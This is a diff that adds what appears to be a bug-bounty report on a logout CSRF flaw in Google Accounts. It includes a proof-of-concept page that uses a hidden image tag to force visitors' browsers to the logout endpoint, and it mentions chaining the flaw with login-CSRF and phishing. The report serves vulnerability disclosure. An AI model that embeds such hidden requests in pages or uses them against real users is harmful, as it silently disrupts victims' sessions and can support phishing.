@@ -1,0 +1,32 @@
+Report Title: Cross-Site Request Forgery (CSRF) in Google Accounts Logout handler allows remote force logout of active user sessions
+
+Target Product: Google Accounts (accounts.google.com)
+Vulnerability Type: Cross-Site Request Forgery (CSRF)
+Severity: Low
+
+Description:
+I have discovered a Cross-Site Request Forgery (CSRF) vulnerability in Google's central authentication portal. The endpoint responsible for terminating user sessions, /Logout, is implemented as an idempotent GET handler and does not validate any cryptographic state tokens (anti-XSRF parameters).
+
+An attacker can leverage this to forcefully log out any Google user. By embedding a hidden image source or script pointing to the logout endpoint inside an external web page, any logged-in victim who visits the attacker's site will have their active Google session immediately destroyed. This disrupts active workflows across Gmail, Docs, and Google Cloud, and can be chained with login-CSRF to authenticate the victim into an attacker-controlled workspace.
+
+Detailed Reproduction Steps:
+Log in to your Google Account (e.g., Gmail, Drive) in your primary browser window.
+Create an external proof-of-concept HTML page hosted on an attacker-controlled server (e.g., https://attacker-exploit-server.com/index.html) containing the following code:
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Innocent-Looking Kitten Portal</title>
+</head>
+<body>
+    <h1>Look at this kitten!</h1>
+    <!-- Hidden image tag that forces the browser to request the Google logout endpoint -->
+    <img src="https://accounts.google.com/Logout" style="display:none;" />
+</body>
+</html>
+Open a new tab in the same browser and navigate to the attacker's portal: https://attacker-exploit-server.com/index.html.
+Observe that the browser attempts to fetch the image source, automatically transmitting the user's ambient session cookies (SID, HSID, SSID) along with the cross-origin request.
+Navigate back to Gmail (mail.google.com) or Google Drive (drive.google.com) and refresh the page.
+Observe that you have been successfully de-authenticated and are redirected to the Google Sign-In portal.
+Impact:
+An attacker can silently terminate active Google sessions for arbitrary users. This can be weaponized to cause user frustration, disrupt active enterprise cloud deployments, or set up sophisticated phishing/credential harvesting attacks.
